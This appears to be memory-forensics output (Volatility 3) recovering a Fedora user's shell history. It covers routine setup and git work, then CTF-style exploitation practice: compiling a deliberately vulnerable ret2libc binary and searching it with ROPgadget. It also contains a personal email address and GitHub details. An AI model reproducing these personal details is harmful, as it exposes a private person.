@@ -1,0 +1,1853 @@
+Volatility 3 Framework 2.28.2
+
+PID	Process	CommandTime	Command	Technique	InHistoryFile	Address
+
+20336	fish	2026-03-16 18:07:07.000000 UTC	which fish	yaml	yes	0x7f0903a5c000
+20336	fish	2026-03-16 18:07:46.000000 UTC	echo "$(command -v fish)" | sudo tee -a /etc/shells	yaml	yes	0x7f0903a5c025
+20336	fish	2026-03-16 18:08:04.000000 UTC	chsh -s "$(command -v fish)"	yaml	yes	0x7f0903a5c073
+20336	fish	2026-03-16 18:09:58.000000 UTC	sudo rpm --import https://packages.microsoft.com
+sudo sh -c 'echo -e "[code]\nname=Visual Studio Code\nbaseurl=https://packages.microsoft.com\nenabled=1\ngpgcheck=1\ngpgkey=https://packages.microsoft.com" > /etc/yum.repos.d/vscode.repo'	yaml	yes	0x7f0903a5c0aa
+20336	fish	2026-03-16 18:10:08.000000 UTC	dnf check-update	yaml	yes	0x7f0903a5c1b7
+20336	fish	2026-03-16 18:11:55.000000 UTC	sudo rpm --import https://packages.microsoft.com/keys/microsoft.asc	yaml	yes	0x7f0903a5c1e2
+20336	fish	2026-03-16 18:12:48.000000 UTC	shell	yaml	yes	0x7f0903a5c240
+20336	fish	2026-03-16 18:12:52.000000 UTC	ubuntu	yaml	yes	0x7f0903a5c260
+20336	fish	2026-03-16 18:12:54.000000 UTC	fedora	yaml	yes	0x7f0903a5c281
+20336	fish	2026-03-16 18:13:56.000000 UTC	printf "[code]\nname=Visual Studio Code\nbaseurl=https://packages.microsoft.com/yumrepos/vscode\nenabled=1\ngpgcheck=1\ngpgkey=https://packages.microsoft.com/keys/microsoft.asc" | sudo tee /etc/yum.repos.d/vscode.repo	yaml	yes	0x7f0903a5c2a2
+20336	fish	2026-03-16 18:14:09.000000 UTC	sudo dnf check-update	yaml	yes	0x7f0903a5c3c7
+20336	fish	2026-03-16 18:14:14.000000 UTC	sudo dnf install code	yaml	yes	0x7f0903a5c3f7
+20336	fish	2026-03-16 18:14:35.000000 UTC	sudo dnf install python3	yaml	yes	0x7f0903a5c427
+20336	fish	2026-03-16 18:14:43.000000 UTC	sudo dnf install gcc	yaml	yes	0x7f0903a5c45a
+20336	fish	2026-03-16 18:14:59.000000 UTC	sudo dnf install git	yaml	yes	0x7f0903a5c489
+20336	fish	2026-03-16 18:15:24.000000 UTC	sudo apt insatll openjdk-21-jdk	yaml	yes	0x7f0903a5c4b8
+20336	fish	2026-03-16 18:15:32.000000 UTC	sudo dnf install openjdk-21-jdk	yaml	yes	0x7f0903a5c4f2
+20336	fish	2026-03-16 18:15:59.000000 UTC	sna	yaml	yes	0x7f0903a5c52c
+20336	fish	2026-03-16 18:16:01.000000 UTC	snap	yaml	yes	0x7f0903a5c54a
+20336	fish	2026-03-16 18:16:37.000000 UTC	snap install ghidra	yaml	yes	0x7f0903a5c569
+20336	fish	2026-03-16 18:17:55.000000 UTC	sudo dnf install ghidra	yaml	yes	0x7f0903a5c597
+20336	fish	2026-03-16 18:19:10.000000 UTC	sudo dnf install obsidian	yaml	yes	0x7f0903a5c5c9
+20336	fish	2026-03-16 18:21:57.000000 UTC	obsidian	yaml	yes	0x7f0903a5c5fd
+20336	fish	2026-03-16 23:37:57.000000 UTC	systemd-analyze tpm2-capabiliies	yaml	yes	0x7f0903a5c620
+20336	fish	2026-03-16 23:38:01.000000 UTC	systemd-analyze tpm2-capabilities	yaml	yes	0x7f0903a5c65b
+20336	fish	2026-03-16 23:39:09.000000 UTC	`111111111111111111111111111111111111	yaml	yes	0x7f0903a5c697
+20336	fish	2026-03-16 23:39:16.000000 UTC	CLEAR	yaml	yes	0x7f0903a5c6d7
+20336	fish	2026-03-16 23:39:25.000000 UTC	systemd-analyze tpm2-capabilitie	yaml	yes	0x7f0903a5c6f7
+20336	fish	2026-03-16 23:39:31.000000 UTC	sudo dnf install systemd-tpm2-generator	yaml	yes	0x7f0903a5c732
+20336	fish	2026-03-16 23:40:10.000000 UTC	ls /dev/tpmrm0	yaml	yes	0x7f0903a5c774
+20336	fish	2026-03-16 23:41:13.000000 UTC	sudo systemd-cryptenroll --tpm2-device=auto --tpm2-pcrs=0+7 /dev/nvme0n1p3	yaml	yes	0x7f0903a5c7b8
+20336	fish	2026-03-16 23:42:18.000000 UTC	vim	yaml	yes	0x7f0903a5c83b
+20336	fish	2026-03-16 23:42:47.000000 UTC	sudo vim /etc/crypttab	yaml	yes	0x7f0903a5c859
+20336	fish	2026-03-16 23:43:21.000000 UTC	sudo dracut -f	yaml	yes	0x7f0903a5c8a7
+20336	fish	2026-03-17 13:39:20.000000 UTC	sudo dnf install libsecret-devel	yaml	yes	0x7f0903a5c8d0
+20336	fish	2026-03-17 13:39:58.000000 UTC	cd /usr/share/doc/git/contrib/credential/libsecret	yaml	yes	0x7f0903a5c90b
+20336	fish	2026-03-17 13:40:21.000000 UTC	libsecret	yaml	yes	0x7f0903a5c958
+20336	fish	2026-03-17 13:41:55.000000 UTC	find /usr/share -name "git-credential-libsecret.c" 2>/dev/null	yaml	yes	0x7f0903a5c97c
+20336	fish	2026-03-17 13:43:10.000000 UTC	mv ~/Downloads/gcm-linux-x64-2.7.3.tar.gz ./	yaml	yes	0x7f0903a5c9ef
+20336	fish	2026-03-17 13:43:18.000000 UTC	tar -xf gcm-linux-x64-2.7.3.tar.gz	yaml	yes	0x7f0903a5ca75
+20336	fish	2026-03-17 13:44:30.000000 UTC	mv Repos GCM	yaml	yes	0x7f0903a5cadc
+20336	fish	2026-03-17 13:44:35.000000 UTC	mkdir Repos	yaml	yes	0x7f0903a5cb18
+20336	fish	2026-03-17 13:45:49.000000 UTC	vim githubtoken.txt	yaml	yes	0x7f0903a5cb3e
+20336	fish	2026-03-17 13:46:31.000000 UTC	cat ../githubtoken.txt	yaml	yes	0x7f0903a5cb6c
+20336	fish	2026-03-17 13:46:35.000000 UTC	git clone https://github.com/braidena/cse5280-robot-arm-bames2024.git	yaml	yes	0x7f0903a5cbbf
+20336	fish	2026-03-17 13:47:25.000000 UTC	git config --global user.email "braiden.ames@gmail.com"	yaml	yes	0x7f0903a5cc1f
+20336	fish	2026-03-17 13:47:36.000000 UTC	git config --global user.name "braidena"	yaml	yes	0x7f0903a5cc71
+20336	fish	2026-03-17 13:47:38.000000 UTC	git commit -m "Edit"	yaml	yes	0x7f0903a5ccb4
+20336	fish	2026-03-17 13:48:02.000000 UTC	cd GCM/	yaml	yes	0x7f0903a5cce3
+20336	fish	2026-03-17 13:48:06.000000 UTC	./git-credential-manager configure	yaml	yes	0x7f0903a5cd19
+20336	fish	2026-03-17 13:48:20.000000 UTC	cd cse5280-robot-arm-bames2024/	yaml	yes	0x7f0903a5cd56
+20336	fish	2026-03-17 13:50:15.000000 UTC	git config --global credential.credentialStore secretservice	yaml	yes	0x7f0903a5cdbc
+20336	fish	2026-03-17 14:35:54.000000 UTC	sudo dnf install discord	yaml	yes	0x7f0903a5ce13
+20336	fish	2026-03-17 15:54:53.000000 UTC	mv ~/Downloads/	yaml	yes	0x7f0903a5ce46
+20336	fish	2026-03-17 15:54:57.000000 UTC	mv ~/Downloads/robotArm.ipynb ./	yaml	yes	0x7f0903a5ce8c
+20336	fish	2026-03-17 15:55:07.000000 UTC	git commit -m "Final edit"	yaml	yes	0x7f0903a5cefa
+20336	fish	2026-03-17 15:56:02.000000 UTC	mv ~/Videos/Screencasts/Screencast\ From\ 2026-03-17\ 11-52-41.mp4 ./	yaml	yes	0x7f0903a5cf2f
+20336	fish	2026-03-17 15:56:13.000000 UTC	mv ~/Videos/Screencasts/Screencast\ From\ 2026-03-17\ 11-53-02.mp4 ./	yaml	yes	0x7f0903a5cfed
+20336	fish	2026-03-17 15:56:23.000000 UTC	mv Screencast\ From\ 2026-03-17\ 11-52-41.mp4 vid1.mp4	yaml	yes	0x7f0903a5d0ab
+20336	fish	2026-03-17 15:56:35.000000 UTC	mv Screencast\ From\ 2026-03-17\ 11-53-02.mp4 vid2.mp4	yaml	yes	0x7f0903a5d13c
+20336	fish	2026-03-17 15:56:43.000000 UTC	git commit -m "Added videos"	yaml	yes	0x7f0903a5d1cd
+20336	fish	2026-03-17 16:14:08.000000 UTC	g++	yaml	yes	0x7f0903a5d204
+20336	fish	2026-03-17 16:14:31.000000 UTC	rust	yaml	yes	0x7f0903a5d222
+20336	fish	2026-03-17 16:14:38.000000 UTC	sudo dnf install rust	yaml	yes	0x7f0903a5d241
+20336	fish	2026-03-17 16:17:17.000000 UTC	git clone https://github.com/braidena/RustAndCDataStructs.git	yaml	yes	0x7f0903a5d271
+20336	fish	2026-03-17 16:18:19.000000 UTC	rm c++	yaml	yes	0x7f0903a5d2c9
+20336	fish	2026-03-17 16:20:37.000000 UTC	mv cPlus cPlus.cpp	yaml	yes	0x7f0903a5d2fd
+20336	fish	2026-03-17 16:20:59.000000 UTC	vim rusty.rs	yaml	yes	0x7f0903a5d33f
+20336	fish	2026-03-17 16:21:54.000000 UTC	git commit -m "Added blank files"	yaml	yes	0x7f0903a5d366
+20336	fish	2026-03-17 16:31:41.000000 UTC	git clone https://github.com/braidena/CTFChallenges.git	yaml	yes	0x7f0903a5d3a2
+20336	fish	2026-03-17 17:31:59.000000 UTC	git commit -m "Finished c++ implementation, stack and queue"	yaml	yes	0x7f0903a5d3f4
+20336	fish	2026-03-17 18:03:32.000000 UTC	git commit -m "Finished rust"	yaml	yes	0x7f0903a5d44b
+20336	fish	2026-03-17 21:45:02.000000 UTC	cd Public/	yaml	yes	0x7f0903a5d483
+20336	fish	2026-03-17 21:45:43.000000 UTC	cd Repos/ls	yaml	yes	0x7f0903a5d4bf
+20336	fish	2026-03-17 21:45:49.000000 UTC	cd RustAndCDataStructs/	yaml	yes	0x7f0903a5d4e5
+20336	fish	2026-03-17 21:55:07.000000 UTC	c++ cPlus.cpp	yaml	yes	0x7f0903a5d53b
+20336	fish	2026-03-17 21:55:22.000000 UTC	./a.out	yaml	yes	0x7f0903a5d57c
+20336	fish	2026-03-17 22:26:52.000000 UTC	rustc rusty.rs	yaml	yes	0x7f0903a5d59e
+20336	fish	2026-03-17 22:27:42.000000 UTC	./rusty	yaml	yes	0x7f0903a5d5df
+20336	fish	2026-03-17 23:12:11.000000 UTC	git commit -m "Finished"	yaml	yes	0x7f0903a5d601
+20336	fish	2026-03-17 23:32:28.000000 UTC	rm robotarm.py	yaml	yes	0x7f0903a5d634
+20336	fish	2026-03-17 23:32:32.000000 UTC	rm Using\ Reference\ Types\ Assignment.pdf	yaml	yes	0x7f0903a5d678
+20336	fish	2026-03-17 23:32:36.000000 UTC	unzip docker-lab.zip	yaml	yes	0x7f0903a5d6fa
+20336	fish	2026-03-17 23:32:39.000000 UTC	cd docker-lab/	yaml	yes	0x7f0903a5d747
+20336	fish	2026-03-17 23:36:49.000000 UTC	docker	yaml	yes	0x7f0903a5d78b
+20336	fish	2026-03-17 23:37:00.000000 UTC	sudo dnf install docker	yaml	yes	0x7f0903a5d7ac
+20336	fish	2026-03-17 23:37:40.000000 UTC	docker build -t dockerfil ./	yaml	yes	0x7f0903a5d7de
+20336	fish	2026-03-17 23:37:46.000000 UTC	sudo docker build -t dockerfil ./	yaml	yes	0x7f0903a5d827
+20336	fish	2026-03-17 23:41:52.000000 UTC	a	yaml	yes	0x7f0903a5d875
+20336	fish	2026-03-17 23:42:07.000000 UTC	# Start Docker
+sudo systemctl start docker
+
+# (Optional) Make it start automatically on boot
+sudo systemctl enable docker
+
+# Verify it's running
+docker info
+
+# Now run the lab
+docker-compose up --build	yaml	yes	0x7f0903a5d891
+20336	fish	2026-03-17 23:48:59.000000 UTC	docker run	yaml	yes	0x7f0903a5d97f
+20336	fish	2026-03-17 23:49:02.000000 UTC	docker run ./	yaml	yes	0x7f0903a5d9a4
+20336	fish	2026-03-17 23:49:07.000000 UTC	sudo docker run ./	yaml	yes	0x7f0903a5d9de
+20336	fish	2026-03-17 23:50:05.000000 UTC	docker-compose up --build	yaml	yes	0x7f0903a5da1d
+20336	fish	2026-03-17 23:51:55.000000 UTC	docker-compose down --remove-orphans
+docker rm -f juiceshop security-tools 2>/dev/null
+docker network prune -f	yaml	yes	0x7f0903a5da51
+20336	fish	2026-03-17 23:52:02.000000 UTC	sudo docker-compose down --remove-orphans
+docker rm -f juiceshop security-tools 2>/dev/null
+docker network prune -f	yaml	yes	0x7f0903a5dadc
+20336	fish	2026-03-17 23:53:11.000000 UTC	./de	yaml	yes	0x7f0903a5db6c
+20336	fish	2026-03-17 23:53:15.000000 UTC	chmod +x demo.sh	yaml	yes	0x7f0903a5db8b
+20336	fish	2026-03-17 23:53:17.000000 UTC	./demo.sh	yaml	yes	0x7f0903a5dbcd
+20336	fish	2026-03-17 23:53:25.000000 UTC	sudo ./demo.sh	yaml	yes	0x7f0903a5dbf1
+20336	fish	2026-03-17 23:53:38.000000 UTC	sudo dnf install recon-ng	yaml	yes	0x7f0903a5dc33
+20336	fish	2026-03-17 23:55:56.000000 UTC	sudo docker-compose down --remove-orphans
+sudo docker rm -f juiceshop security-tools 2>/dev/null
+sudo docker network prune -f	yaml	yes	0x7f0903a5dc67
+20336	fish	2026-03-17 23:55:59.000000 UTC	sudo docker-compose up --build	yaml	yes	0x7f0903a5dd01
+20336	fish	2026-03-17 23:56:16.000000 UTC	sudo docker exec -it security-tools bash	yaml	yes	0x7f0903a5dd3a
+20336	fish	2026-03-17 23:56:27.000000 UTC	docker exec -it security-tools bash	yaml	yes	0x7f0903a5dd7d
+20336	fish	2026-03-18 00:06:24.000000 UTC	rm -rf docker-lab	yaml	yes	0x7f0903a5ddbb
+20336	fish	2026-03-18 00:09:33.000000 UTC	pip install scapy	yaml	yes	0x7f0903a5de01
+20336	fish	2026-03-18 00:09:44.000000 UTC	wireshark	yaml	yes	0x7f0903a5de2d
+20336	fish	2026-03-18 00:10:11.000000 UTC	sudo wireshark	yaml	yes	0x7f0903a5de51
+20336	fish	2026-03-18 00:11:44.000000 UTC	scapy	yaml	yes	0x7f0903a5de7a
+20336	fish	2026-03-18 00:13:13.000000 UTC	vim arp_scanner.py	yaml	yes	0x7f0903a5de9a
+20336	fish	2026-03-18 00:14:04.000000 UTC	sudo python3 arp_scanner.py	yaml	yes	0x7f0903a5dee5
+20336	fish	2026-03-18 00:15:15.000000 UTC	zip arp_packets.pcapng arp_scanner.py	yaml	yes	0x7f0903a5df39
+20336	fish	2026-03-18 00:15:29.000000 UTC	zip -h	yaml	yes	0x7f0903a5dfb0
+20336	fish	2026-03-18 00:16:10.000000 UTC	zip arp_packets.pcapng arp_scanner.py question2.zip	yaml	yes	0x7f0903a5dfd1
+20336	fish	2026-03-18 00:16:44.000000 UTC	zip arpChal.zip arp_packets.pcapng  arp_scanner.py	yaml	yes	0x7f0903a5e056
+20336	fish	2026-03-18 00:26:14.000000 UTC	rm randomly_generated_pcap1.pcap	yaml	yes	0x7f0903a5e0da
+20336	fish	2026-03-18 00:26:19.000000 UTC	unzip arpChal.zip	yaml	yes	0x7f0903a5e142
+20336	fish	2026-03-18 00:26:25.000000 UTC	rm arp_packets.pcapng	yaml	yes	0x7f0903a5e189
+20336	fish	2026-03-18 00:26:27.000000 UTC	rm arp_scanner.py	yaml	yes	0x7f0903a5e1db
+20336	fish	2026-03-18 00:26:33.000000 UTC	unzip assignment.zip	yaml	yes	0x7f0903a5e225
+20336	fish	2026-03-18 00:26:50.000000 UTC	docker build -t dockerfile ./	yaml	yes	0x7f0903a5e272
+20336	fish	2026-03-18 00:26:55.000000 UTC	sudo docker build -t dockerfile ./	yaml	yes	0x7f0903a5e2bc
+20336	fish	2026-03-18 00:27:42.000000 UTC	docker run dockerfile	yaml	yes	0x7f0903a5e30b
+20336	fish	2026-03-18 00:27:46.000000 UTC	sudo docker run dockerfile	yaml	yes	0x7f0903a5e33b
+20336	fish	2026-03-18 00:27:55.000000 UTC	cd 1/	yaml	yes	0x7f0903a5e370
+20336	fish	2026-03-18 00:28:10.000000 UTC	sudo docker run -it dockerfile	yaml	yes	0x7f0903a5e3a2
+20336	fish	2026-03-18 00:53:26.000000 UTC	rm -rf ./	yaml	yes	0x7f0903a5e3db
+20336	fish	2026-03-20 00:47:13.000000 UTC	sudo dnf upgrade	yaml	yes	0x7f0903a5e411
+20336	fish	2026-03-30 16:30:16.000000 UTC	rm vulnerableConsole	yaml	yes	0x7f0903a5e43c
+20336	fish	2026-03-30 16:30:24.000000 UTC	gcc -m32 -h	yaml	yes	0x7f0903a5e48c
+20336	fish	2026-03-30 16:33:20.000000 UTC	sudo dnf install glibc-devel-0:2.42-4.fc43.i686	yaml	yes	0x7f0903a5e4b2
+20336	fish	2026-03-30 16:34:43.000000 UTC	sudo dnf install glibc-devel.i686 --best --allowerasing	yaml	yes	0x7f0903a5e4fc
+20336	fish	2026-03-30 16:35:27.000000 UTC	gcc -m32 ret2libc.c -o vulnerableConsole	yaml	yes	0x7f0903a5e54e
+20336	fish	2026-03-30 16:35:33.000000 UTC	checksec	yaml	yes	0x7f0903a5e5ab
+20336	fish	2026-03-30 16:35:44.000000 UTC	checksec vulnerableConsole	yaml	yes	0x7f0903a5e5ce
+20336	fish	2026-03-30 16:35:49.000000 UTC	checksec -f vulnerableConsole	yaml	yes	0x7f0903a5e624
+20336	fish	2026-03-30 16:37:38.000000 UTC	gcc -m32 -fPIE ret2libc.c -o vulnerableConsole	yaml	yes	0x7f0903a5e67d
+20336	fish	2026-03-30 16:39:29.000000 UTC	sudo dnf install pwntools	yaml	yes	0x7f0903a5e6f8
+20336	fish	2026-03-30 16:39:37.000000 UTC	sudo dnf install pwntool	yaml	yes	0x7f0903a5e72c
+20336	fish	2026-03-30 16:40:59.000000 UTC	sudo dnf install cmake make gcc-c++	yaml	yes	0x7f0903a5e75f
+20336	fish	2026-03-30 16:41:16.000000 UTC	pip install pwntools	yaml	yes	0x7f0903a5e79d
+20336	fish	2026-03-30 16:50:15.000000 UTC	gdb	yaml	yes	0x7f0903a5e7cc
+20336	fish	2026-03-30 16:50:24.000000 UTC	sudo dnf install pwndbg	yaml	yes	0x7f0903a5e7ea
+20336	fish	2026-03-30 16:51:20.000000 UTC	git clone https://github.com/pwndbg/pwndbg	yaml	yes	0x7f0903a5e81c
+20336	fish	2026-03-30 16:51:35.000000 UTC	cd pwndbg/	yaml	yes	0x7f0903a5e861
+20336	fish	2026-03-30 16:51:45.000000 UTC	./setup.sh	yaml	yes	0x7f0903a5e89d
+20336	fish	2026-03-30 17:20:35.000000 UTC	git commit -m "new machine, updated offsets"	yaml	yes	0x7f0903a5e8c2
+20336	fish	2026-03-30 17:21:40.000000 UTC	sudo dnf install ropper	yaml	yes	0x7f0903a5e909
+20336	fish	2026-03-30 17:21:48.000000 UTC	ropper	yaml	yes	0x7f0903a5e93b
+20336	fish	2026-03-30 17:22:19.000000 UTC	sudo pip install ropper capstone filebytes	yaml	yes	0x7f0903a5e95c
+20336	fish	2026-03-30 17:23:29.000000 UTC	pip	yaml	yes	0x7f0903a5e9a1
+20336	fish	2026-03-30 17:23:31.000000 UTC	pipx	yaml	yes	0x7f0903a5e9bf
+20336	fish	2026-03-30 17:23:36.000000 UTC	sudo dnf install pipx	yaml	yes	0x7f0903a5e9de
+20336	fish	2026-03-30 17:23:47.000000 UTC	pipx install ropper	yaml	yes	0x7f0903a5ea0e
+20336	fish	2026-03-30 17:24:03.000000 UTC	pipx install filebytes	yaml	yes	0x7f0903a5ea3c
+20336	fish	2026-03-30 17:24:12.000000 UTC	sudo dnf install ropgadget	yaml	yes	0x7f0903a5ea6d
+20336	fish	2026-03-30 17:24:20.000000 UTC	pipx install ropgadget	yaml	yes	0x7f0903a5eaa2
+20336	fish	2026-03-30 17:24:25.000000 UTC	ropgadget	yaml	yes	0x7f0903a5ead3
+20336	fish	2026-03-30 17:24:28.000000 UTC	ROPgadget	yaml	yes	0x7f0903a5eaf7
+20336	fish	2026-03-30 17:24:46.000000 UTC	ROPgadget vulnerableConsole	yaml	yes	0x7f0903a5eb1b
+20336	fish	2026-03-30 17:24:56.000000 UTC	ROPgadget --binary vulnerableConsole	yaml	yes	0x7f0903a5eb72
+20336	fish	2026-03-30 17:25:07.000000 UTC	ROPgadget --binary vulnerableConsole | pop	yaml	yes	0x7f0903a5ebd2
+20336	fish	2026-03-30 17:25:13.000000 UTC	ROPgadget --binary vulnerableConsole | grep pop	yaml	yes	0x7f0903a5ec38
+20336	fish	2026-03-30 17:25:20.000000 UTC	ROPgadget --binary vulnerableConsole | grep pop edi	yaml	yes	0x7f0903a5eca3
+20336	fish	2026-03-30 17:25:28.000000 UTC	ROPgadget --binary vulnerableConsole | grep "pop edi"	yaml	yes	0x7f0903a5ed12
+20336	fish	2026-03-31 13:50:01.000000 UTC	history | grep gcc	yaml	yes	0x7f0903a5ed83
+20336	fish	2026-03-31 14:53:10.000000 UTC	ROPgadget --binary vulnerableConsole | grep "leave; ret"	yaml	yes	0x7f0903a5edb0
+20336	fish	2026-03-31 14:53:37.000000 UTC	ROPgadget --h	yaml	yes	0x7f0903a5ee24
+20336	fish	2026-03-31 15:06:47.000000 UTC	sudo snap install ghidra	yaml	yes	0x7f0903a5ee4c
+20336	fish	2026-03-31 15:08:23.000000 UTC	vim $GHIDRA_ROOT/support	yaml	yes	0x7f0903a5ee7f
+20336	fish	2026-03-31 15:08:50.000000 UTC	cd $GHIDRA_ROOT	yaml	yes	0x7f0903a5eeb2
+20336	fish	2026-03-31 15:09:45.000000 UTC	cd /opt/	yaml	yes	0x7f0903a5eedc
+20336	fish	2026-03-31 15:10:39.000000 UTC	cd ~/snap/ghidra/current/.config/ghidra/ghidra_12.0_PUBLIC/	yaml	yes	0x7f0903a5ef14
+20336	fish	2026-03-31 15:11:09.000000 UTC	cd .ghidra	yaml	yes	0x7f0903a5efb2
+20336	fish	2026-03-31 15:11:21.000000 UTC	cd .config/	yaml	yes	0x7f0903a5efd7
+20336	fish	2026-03-31 15:11:23.000000 UTC	cd ghidra/	yaml	yes	0x7f0903a5f015
+20336	fish	2026-03-31 15:11:25.000000 UTC	cd ghidra_12.0_PUBLIC/	yaml	yes	0x7f0903a5f051
+20336	fish	2026-03-31 15:14:53.000000 UTC	cd current/	yaml	yes	0x7f0903a5f0a5
+20336	fish	2026-03-31 15:15:42.000000 UTC	sudo snap remove ghidra	yaml	yes	0x7f0903a5f0e3
+20336	fish	2026-03-31 15:17:14.000000 UTC	unzip ~/Downloads/ -o ./	yaml	yes	0x7f0903a5f115
+20336	fish	2026-03-31 15:17:19.000000 UTC	unzip ~/Downloads/ghidra_12.0.4_PUBLIC_20260303.zip -o ./	yaml	yes	0x7f0903a5f16d
+20336	fish	2026-03-31 15:17:36.000000 UTC	unzip -h	yaml	yes	0x7f0903a5f207
+20336	fish	2026-03-31 15:18:08.000000 UTC	unzip -d ./ Downloads/ghidra_12.0.4_PUBLIC_20260303.zip	yaml	yes	0x7f0903a5f22a
+20336	fish	2026-03-31 15:18:18.000000 UTC	cd ghidra_12.0.4_PUBLIC/	yaml	yes	0x7f0903a5f2c0
+20336	fish	2026-03-31 15:19:32.000000 UTC	ls /usr/lib/jvm	yaml	yes	0x7f0903a5f318
+20336	fish	2026-03-31 15:19:52.000000 UTC	ls /usr/lib/jvm/java-25-openjdk/	yaml	yes	0x7f0903a5f35e
+20336	fish	2026-03-31 15:21:42.000000 UTC	sudo dnf install java-21-openjdk-devel	yaml	yes	0x7f0903a5f3c6
+20336	fish	2026-03-31 15:22:17.000000 UTC	./ghidraRun	yaml	yes	0x7f0903a5f407
+20336	fish	2026-03-31 15:22:42.000000 UTC	cd support/	yaml	yes	0x7f0903a5f42d
+20336	fish	2026-03-31 15:22:47.000000 UTC	vim launch.properties	yaml	yes	0x7f0903a5f46b
+20336	fish	2026-03-31 15:23:29.000000 UTC	../ghidraRun	yaml	yes	0x7f0903a5f4bc
+20336	fish	2026-03-31 15:38:35.000000 UTC	ROPgadget --binary vulnerableConsole | grep "leave"	yaml	yes	0x7f0903a5f4e3
+20336	fish	2026-03-31 15:46:52.000000 UTC	echo $shell	yaml	yes	0x7f0903a5f552
+20336	fish	2026-03-31 15:47:19.000000 UTC	vim ~/.bashrc	yaml	yes	0x7f0903a5f578
+20336	fish	2026-03-31 15:49:10.000000 UTC	alias ghidra=~/ghidra_12.0.4_PUBLIC/ghidraRun	yaml	yes	0x7f0903a5f5b9
+20336	fish	2026-03-31 15:49:13.000000 UTC	funcsave ghidra	yaml	yes	0x7f0903a5f601
+20336	fish	2026-03-31 15:50:35.000000 UTC	ldd (which ls) | grep libc	yaml	yes	0x7f0903a5f62b
+20336	fish	2026-03-31 15:50:51.000000 UTC	ldd vulnerableConsole	yaml	yes	0x7f0903a5f660
+20336	fish	2026-03-31 15:51:12.000000 UTC	cd Repos/CTFChallenges/	yaml	yes	0x7f0903a5f6b1
+20336	fish	2026-03-31 15:51:17.000000 UTC	cp /lib/libc.so.6 ./	yaml	yes	0x7f0903a5f707
+20336	fish	2026-03-31 15:51:40.000000 UTC	git commit -m "Added libc and expanded upon pwn script"	yaml	yes	0x7f0903a5f75d
+20336	fish	2026-03-31 16:34:50.000000 UTC	mkdir ret2win	yaml	yes	0x7f0903a5f7af
+20336	fish	2026-03-31 16:34:54.000000 UTC	mkdir ret2libc	yaml	yes	0x7f0903a5f7d7
+20336	fish	2026-03-31 16:35:08.000000 UTC	mv chalWHJ chalWHJ.c chalWHJ.dSYM.zip ret2win	yaml	yes	0x7f0903a5f800
+20336	fish	2026-03-31 16:35:19.000000 UTC	mv solve.py ret2win	yaml	yes	0x7f0903a5f894
+20336	fish	2026-03-31 16:35:29.000000 UTC	mv '#include' Makefile ret2win	yaml	yes	0x7f0903a5f8e8
+20336	fish	2026-03-31 16:35:41.000000 UTC	mkdir dockerStuff	yaml	yes	0x7f0903a5f958
+20336	fish	2026-03-31 16:35:58.000000 UTC	mv '#include' Makefile dockerStuff/	yaml	yes	0x7f0903a5f984
+20336	fish	2026-03-31 16:39:14.000000 UTC	ROPgadget --binary vulnerableConsole | grep "pop ebp"	yaml	yes	0x7f0903a5f9fe
+20336	fish	2026-03-31 16:39:17.000000 UTC	ROPgadget --binary vulnerableConsole | grep "pop ebc"	yaml	yes	0x7f0903a5fa6f
+20336	fish	2026-03-31 16:46:47.000000 UTC	ROPgadget --binary vulnerableConsole | grep "push ebp"	yaml	yes	0x7f0903a5fae0
+20336	fish	2026-03-31 16:46:53.000000 UTC	ROPgadget --binary vulnerableConsole | grep "push esp"	yaml	yes	0x7f0903a5fb52
+20336	fish	2026-03-31 16:47:54.000000 UTC	ROPgadget --binary libc.so.6 | grep "mov ebp, esp"	yaml	yes	0x7f0903a5fbc4
+20336	fish	2026-03-31 16:48:29.000000 UTC	ROPgadget --binary libc.so.6 | grep "push esp; pop ebp"	yaml	yes	0x7f0903a5fc2a
+20336	fish	2026-03-31 16:48:49.000000 UTC	ROPgadget --binary libc.so.6 | grep "push esp"	yaml	yes	0x7f0903a5fc95
+20336	fish	2026-03-31 16:48:57.000000 UTC	ROPgadget --binary libc.so.6 | grep "push esp; pop"	yaml	yes	0x7f0903a5fcf7
+20336	fish	2026-03-31 16:50:45.000000 UTC	ROPgadget --binary vulnerableConsole | grep "mov ebp, esp"	yaml	yes	0x7f0903a5fd5e
+20336	fish	2026-03-31 16:51:22.000000 UTC	ROPgadget --binary vulnerableConsole | grep "esp; ret"	yaml	yes	0x7f0903a5fdd4
+20336	fish	2026-03-31 17:16:51.000000 UTC	ROPgadget --binary vulnerableConsole | grep "ebp ; ret"	yaml	yes	0x7f0903a5fe46
+20336	fish	2026-03-31 17:37:45.000000 UTC	ROPgadget --binary vulnerableConsole | grep "esp ; ret"	yaml	yes	0x7f0903a5feb9
+20336	fish	2026-03-31 17:37:59.000000 UTC	ROPgadget --binary libc.so.6 | grep "pop esp"	yaml	yes	0x7f0903a5ff2c
+20336	fish	2026-03-31 17:38:24.000000 UTC	ROPgadget --binary libc.so.6 | grep "pop esp ; ret"	yaml	yes	0x7f0903a5ff8d
+20336	fish	2026-03-31 17:53:51.000000 UTC	ROPgadget --binary libc.so.6 | grep "add  ; ret"	yaml	yes	0x7f0903a5fff4
+20336	fish	2026-03-31 17:54:08.000000 UTC	ROPgadget --binary libc.so.6 | grep "add esp"	yaml	yes	0x7f0903a60058
+20336	fish	2026-03-31 18:03:29.000000 UTC	ROPgadget --binary vulnerableConsole | grep "add esp, 0x100"	yaml	yes	0x7f0903a600b9
+20336	fish	2026-03-31 18:04:16.000000 UTC	ROPgadget --binary vulnerableConsole | grep "add esp, 500"	yaml	yes	0x7f0903a60131
+20336	fish	2026-03-31 18:04:40.000000 UTC	ROPgadget --binary vulnerableConsole | grep "add esp"	yaml	yes	0x7f0903a601a7
+20336	fish	2026-03-31 18:54:46.000000 UTC	ROPgadget --binary vulnerableConsole | grep "add esp, 0x500"	yaml	yes	0x7f0903a60218
+20336	fish	2026-03-31 18:54:50.000000 UTC	ROPgadget --binary vulnerableConsole | grep "add esp, 0x400"	yaml	yes	0x7f0903a60290
+20336	fish	2026-03-31 18:55:09.000000 UTC	ROPgadget --binary vulnerableConsole | grep "pop ebx"	yaml	yes	0x7f0903a60308
+20336	fish	2026-03-31 19:23:36.000000 UTC	gcc -m32 -fPIE -pie -Wl,-z,relro -Wl,-z,now -o vulnerableConsole ret2libc.c	yaml	yes	0x7f0903a60379
+20336	fish	2026-03-31 19:42:24.000000 UTC	vim pwnLibC.py	yaml	yes	0x7f0903a60411
+20336	fish	2026-03-31 19:45:35.000000 UTC	mv libc.so.6 pwnLibC.py ret2libc.c ret2libc	yaml	yes	0x7f0903a60454
+20336	fish	2026-03-31 19:45:43.000000 UTC	mv vulnerableConsole ret2libc	yaml	yes	0x7f0903a604e4
